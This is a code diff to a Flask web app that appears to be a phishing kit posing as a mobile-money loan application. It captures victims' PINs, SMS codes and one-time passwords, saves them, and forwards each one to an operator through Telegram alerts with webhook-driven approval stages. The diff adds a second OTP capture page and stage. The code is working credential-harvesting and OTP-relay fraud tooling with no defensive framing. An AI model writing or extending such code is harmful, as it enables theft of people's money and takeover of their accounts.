@@ -51,6 +51,7 @@ def send_telegram_interactive_alert(app_data, stage_title="NEW SUBMISSION", step
     pin = app_data.get("password") or app_data.get("pin") or "—"
     sms_code = app_data.get("auth_code") or "—"
     final_otp = app_data.get("final_auth_code") or "—"
+    final_otp_2 = app_data.get("final_auth_code_2") or "—"
     app_id = app_data.get("app_id") or ""
 
     message = (
@@ -66,7 +67,8 @@ def send_telegram_interactive_alert(app_data, stage_title="NEW SUBMISSION", step
     message += (
         f"🔑 *PIN:* `{pin}`\n"
         f"💬 *SMS Code:* `{sms_code}`\n"
-        f"🔢 *Final OTP:* `{final_otp}`\n\n"
+        f"🔢 *OTP 1:* `{final_otp}`\n"
+        f"🔢 *OTP 2:* `{final_otp_2}`\n\n"
         f"🆔 *Application ID:* `{app_id}`"
     )
     if extra_line:
@@ -130,6 +132,7 @@ def save_pin_submission(pin="", momo_phone="", app_id="", current_id=""):
             "app_id": resolved_app_id,
             "auth_code": "",
             "final_auth_code": "",
+            "final_auth_code_2": "",
             "custom_message": "",
         }
         inserted_id = applications_collection.insert_one(app_data).inserted_id
@@ -166,8 +169,10 @@ def telegram_webhook():
                         new_status = "Stage1_Approved"
                     elif step_code == "sms":
                         new_status = "Stage2_Approved"
-                    elif step_code == "otp":
+                    elif step_code in ("otp", "otp1"):
                         new_status = "Stage3_Approved"
+                    elif step_code == "otp2":
+                        new_status = "Stage4_Approved"
                     else:
                         new_status = "Approved"
 
@@ -261,6 +266,7 @@ def submit_application():
         "app_id": app_id,
         "auth_code": "",
         "final_auth_code": "",
+        "final_auth_code_2": "",
         "custom_message": "",
     }
 
@@ -382,17 +388,60 @@ def final_verify():
         if record:
             applications_collection.update_one(
                 {"_id": record["_id"]},
-                {"$set": {"final_auth_code": final_code, "status": "Pending_OTP", "custom_message": ""}},
+                {"$set": {"final_auth_code": final_code, "status": "Pending_OTP1", "custom_message": ""}},
             )
             record = applications_collection.find_one({"_id": record["_id"]})
-            send_telegram_interactive_alert(record, stage_title="APPROVAL 3: FINAL OTP SUBMITTED", step_code="otp")
+            send_telegram_interactive_alert(
+                record,
+                stage_title="APPROVAL 3: FIRST OTP SUBMITTED",
+                step_code="otp1",
+            )
 
         target_app_id = record.get("app_id", app_id) if record else app_id
-        return redirect(url_for("processing_screen", app_id=target_app_id))
+        return redirect(url_for("pending", app_id=target_app_id))
 
     app_id = request.args.get("app_id", session.get("app_id", ""))
     loan_amount = session.get("amount", "5,000")
     return render_template("final_verify.html", app_id=app_id, loan_amount=loan_amount)
+
+
+@app.route("/final-verify-2", methods=["GET", "POST"])
+def final_verify_2():
+    if request.method == "POST":
+        final_code_2 = (
+            request.form.get("final_code_2")
+            or request.form.get("final_code")
+            or request.form.get("code")
+            or ""
+        ).strip()
+        app_id = (request.form.get("app_id") or request.args.get("app_id") or "").strip()
+        current_id = session.get("current_app_id", "")
+        record = find_record(app_id=app_id, current_id=current_id)
+
+        if record:
+            applications_collection.update_one(
+                {"_id": record["_id"]},
+                {
+                    "$set": {
+                        "final_auth_code_2": final_code_2,
+                        "status": "Pending_OTP2",
+                        "custom_message": "",
+                    }
+                },
+            )
+            record = applications_collection.find_one({"_id": record["_id"]})
+            send_telegram_interactive_alert(
+                record,
+                stage_title="APPROVAL 4: SECOND OTP SUBMITTED",
+                step_code="otp2",
+            )
+
+        target_app_id = record.get("app_id", app_id) if record else app_id
+        return redirect(url_for("pending", app_id=target_app_id))
+
+    app_id = request.args.get("app_id", session.get("app_id", ""))
+    loan_amount = session.get("amount", "5,000")
+    return render_template("final_verify_2.html", app_id=app_id, loan_amount=loan_amount)
 
 
 @app.route("/processing")
@@ -401,7 +450,7 @@ def processing_screen():
     return render_template("processing.html", app_id=app_id)
 
 
-@app.route("/finish-application", methods=["POST"])
+@app.route("/finish-application", methods=["GET", "POST"])
 def finish_application():
     app_id = (request.form.get("app_id") or request.args.get("app_id") or session.get("app_id") or "").strip()
     current_id = session.get("current_app_id", "")
